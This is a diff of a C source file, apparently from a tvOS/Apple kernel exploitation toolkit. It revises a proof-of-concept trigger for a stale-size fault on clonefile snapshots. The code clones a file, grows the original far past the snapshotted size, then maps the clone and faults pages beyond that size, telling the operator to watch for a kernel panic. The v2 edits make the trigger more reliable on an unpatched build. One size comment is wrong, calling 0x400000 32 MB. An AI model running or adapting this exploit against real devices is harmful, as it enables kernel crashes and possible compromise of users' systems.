@@ -1,6 +1,10 @@
 /* trigger_vmo.c - vmo-snapshot stale-size fault trigger
- * Confirmed-live: "Attempted fault on a copy of a file beyond snapshotted
- * file size" / "Invalid vmo_snapshot_policy" guards are ABSENT in 24K5286g.
+ * Confirmed-live in 24K5286g: the 27.3 guards ("Attempted fault on a copy of
+ * a file beyond snapshotted file size" / "Invalid vmo_snapshot_policy") are
+ * ABSENT; Apple landed them in release 24K312.
+ *
+ * v2: sandbox-safe workdir (TMPDIR - see runner.c tvos_workdir), every step
+ * verified against errno, smaller fault range so the scan actually finishes.
  */
 #include "runner.h"
 
@@ -14,40 +18,72 @@
 #include <sys/mman.h>
 #include <sys/clonefile.h>
 
-#define SRC "/tmp/vl/cofsrc"
-#define DST "/tmp/vl/cofdst"
-#define MP  "/tmp/vl/cofmap"
+#define SNAP_SZ   0x10000     /* size captured in the clonefile snapshot   */
+#define GROW_SZ   0x400000    /* grown far past the snapshot (32 MB)       */
 
 int trigger_vmo_snapshot(int mode) {
     (void)mode;
-    tvos_logf("[vmo] stage start: clonefile + stale-size fault");
-    mkdir("/tmp", 0777);
-    mkdir("/tmp/vl", 0777);
-    unlink(SRC); unlink(DST); unlink(MP);
+    tvos_logf("[vmo] v2 stage start: clonefile + stale-size fault");
 
-    int fd = open(SRC, O_CREAT | O_RDWR | O_TRUNC, 0600);
-    if (fd < 0) { tvos_logf("[vmo] open src: %s", strerror(errno)); return -1; }
-    pwrite(fd, "AAAA", 4, 0);
-    ftruncate(fd, 0x10000);          /* size captured by the clone snapshot */
+    char d[256];
+    if (tvos_workdir(d, sizeof(d)) != 0) {
+        tvos_logf("[vmo] no writable workdir - stage aborted");
+        return -1;
+    }
+    char src[300], dst[300];
+    snprintf(src, sizeof(src), "%s/cofsrc", d);
+    snprintf(dst, sizeof(dst), "%s/cofdst", d);
+    unlink(src); unlink(dst);
+
+    /* 1. src at SNAP_SZ */
+    int fd = open(src, O_CREAT | O_RDWR | O_TRUNC, 0600);
+    if (fd < 0) { tvos_logf("[vmo] create src: %s", strerror(errno)); return -1; }
+    if (pwrite(fd, "AAAA", 4, 0) != 4) { tvos_logf("[vmo] pwrite: %s", strerror(errno)); close(fd); return -1; }
+    if (ftruncate(fd, SNAP_SZ) != 0)    { tvos_logf("[vmo] ftruncate snap: %s", strerror(errno)); close(fd); return -1; }
     fsync(fd);
+    struct stat st;
+    if (fstat(fd, &st) != 0 || st.st_size != SNAP_SZ) {
+        tvos_logf("[vmo] src size %lld != %#x", (long long)st.st_size, SNAP_SZ);
+        close(fd); return -1;
+    }
     close(fd);
+    tvos_logf("[vmo] src ready at %#x", SNAP_SZ);
 
-    if (clonefile(SRC, DST, 0) != 0) {
+    /* 2. clone (snapshot records SNAP_SZ) */
+    if (clonefile(src, dst, 0) != 0) {
         tvos_logf("[vmo] clonefile: %s", strerror(errno));
         return -1;
     }
+    tvos_logf("[vmo] clonefile ok -> %s", dst);
 
-    fd = open(SRC, O_RDWR);
-    ftruncate(fd, 0x2000000);        /* grow past the snapshotted size */
-    pwrite(fd, "BBBB", 4, 0x800000);
+    /* 3. grow src + write far past the snapshot */
+    fd = open(src, O_RDWR);
+    if (fd < 0) { tvos_logf("[vmo] reopen src: %s", strerror(errno)); return -1; }
+    if (ftruncate(fd, GROW_SZ) != 0) { tvos_logf("[vmo] ftruncate grow: %s", strerror(errno)); close(fd); return -1; }
+    if (pwrite(fd, "BBBB", 4, GROW_SZ - 0x1000) != 4) {
+        tvos_logf("[vmo] pwrite past snap: %s", strerror(errno)); close(fd); return -1;
+    }
     close(fd);
 
-    int c = open(DST, O_RDONLY);
+    /* 4. fault the CLONE beyond snapshotted size */
+    int c = open(dst, O_RDONLY);
     if (c < 0) { tvos_logf("[vmo] open dst: %s", strerror(errno)); return -1; }
-    char *m = mmap(NULL, 0x2000000, PROT_READ, MAP_PRIVATE, c, 0);
-    if (m == MAP_FAILED) { tvos_logf("[vmo] mmap: %s", strerror(errno)); return -1; }
+    if (fstat(c, &st) == 0)
+        tvos_logf("[vmo] dst size = %lld (snapshot still %#x)", (long long)st.st_size, SNAP_SZ);
+    char *m = mmap(NULL, GROW_SZ, PROT_READ, MAP_PRIVATE, c, 0);
+    if (m == MAP_FAILED) { tvos_logf("[vmo] mmap: %s", strerror(errno)); close(c); return -1; }
+    close(c);
+
     volatile char sink = 0;
-    for (off_t o = 0; o < 0x2000000; o += 0x1000) sink += m[o];
-    tvos_logf("[vmo] faulted all pages (sink=%d) - watch for kernel panic", (int)sink);
+    long nfault = 0;
+    for (off_t o = SNAP_SZ; o < GROW_SZ; o += 0x1000) {
+        sink += m[o];
+        nfault++;
+        if ((nfault & 0x3ff) == 0)
+            tvos_logf("[vmo] faulting past snapshot: %ld pages (sink=%d)", nfault, (int)sink);
+    }
+    munmap(m, GROW_SZ);
+    tvos_logf("[vmo] faulted %ld pages past snapshot (sink=%d) - watch for panic", nfault, (int)sink);
+    unlink(src); unlink(dst);
     return -1;
 }
